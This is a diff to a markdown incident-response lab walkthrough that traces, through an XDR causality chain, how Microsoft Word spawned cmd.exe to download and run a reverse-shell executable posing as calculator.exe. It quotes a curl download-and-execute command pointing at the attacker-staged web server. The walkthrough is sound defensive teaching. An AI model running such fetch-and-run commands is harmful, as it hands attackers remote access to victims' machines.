@@ -132,20 +132,21 @@ Clearly cmd.exe was the process that invoked plink and as we know now, "calculat
 
 What we still don't know is where the malware came from. However, what's interesting in this causality chain is that calculator.exe was called out by the cmd.exe process on behalf of the Microsoft Word application! One thing to note is that the microsoft word executable is not encircled with red which means XDR knows the application has a trusted signature on it, so there is a possibility that something within the document it was accessing was likely the root cause. What's nice about XDR is that we can see the Causality Group Owner (CGO) command that led to any given process being referenced. If we click on the calculator.exe bubble we can scroll to the right in the process tab (or most any other tab for that matter) to see what specifically called out this exe:
 <img src = 'https://github.com/TechRinger/SecurED/blob/68a3905375e19c826402a0b95054d394e921e8d1/docs/images/contactlist.png'>
-It looks like the "WINWORD.EXE" process was responsible for the executable being launched and specifically the document named "Steph and Chris contacxts list".
-<img src = 'https://github.com/TechRinger/SecurED/blob/9345ab1b9271a7fbaf2ca8b4bce89c9fcb387bff/docs/images/Screenshot%202023-06-22%20at%2012.38.02%20PM.png'>
+It looks like the "WINWORD.EXE" process was responsible for the executable being launched and specifically the document named "Steph and Chris contacts list". To see specifically what this document was doing, we can select the cmd.exe bubble that is to the right of the WINWORD.exe bubble to look for something that will help us out. In this case, the description is sufficient, but there are several places within the alerts/actions pane that will show us the target commands the process made:
+<img src = 'https://github.com/TechRinger/SecurED/blob/3366fd46f04006a2f979cda9a8781db8e2b506d5/docs/images/calculatorcalloutword.png'>
 It looks like the word process spawned a few commands with some very useful information in them:
 
-	curl -o ... http://172.168.160.10/whoami.exe
-	c:\Users\Publice\whoami.exe
+	curl -o ... http://172.168.160.104/calculator.exe
+	c:\Users\Publice\calculator.exe
 
 The most notable thing is that, yet again, we see our public webserver referenced as the location to grab the malware we've seen many times up to this point. But why was this function done via word this time? Things we can infer:
 
 	a) We know that almost all of the malicious files thus far (save for LB3.exe) have been grabbed directly from the web server
 	b) The web server is the only publicly available asset thanks to DNAT (or FQDN with pubilc IP)
-	c) None of the other infected boxes are workstations, which is likely why we don't see WINWORD.exe giving us headaches.
+	c) None of the other infected boxes are workstations, which is likely why we don't see WINWORD.exe giving us headaches anywhere else.
 
-What this tells me is that there was likely a vulnerability on the web server that needs to get patched up, and that if it was exploited and is used as a file server for the whoami.exe malware rather than just placing it directly on the user machines and servers that the attacker was unable to branch out of the DMZ zone. The next course of action they took after staging the reverse shell executable was to try to reach out to users likely via a phishing campaign, enticing them to grab the file and run it to give him access to domain computers.
+What this tells me is that there was likely a vulnerability on the web server that needs to get patched up, and that if it was exploited and is used as a file server for the calculator.exe malware rather than just placing it directly on the user machines and servers that the attacker was unable to branch out of the DMZ zone. The next course of action they took after staging the reverse shell executable was to try to reach out to users likely via a phishing campaign, enticing them to grab the file and run it to give him access to domain computers.
+
 
 Let's see if we can corroborate. Right click on the "chrome.exe" bubble and select "View children" to see why it was included in the causality chain and hopefully we can identify why WINWORD.exe was referenced:
 <img src = 'https://github.com/TechRinger/SecurED/blob/1e5d67dac9c56d37e0116944df97d531d79b2268/docs/images/Screenshot%202023-06-22%20at%201.00.24%20PM.png'>
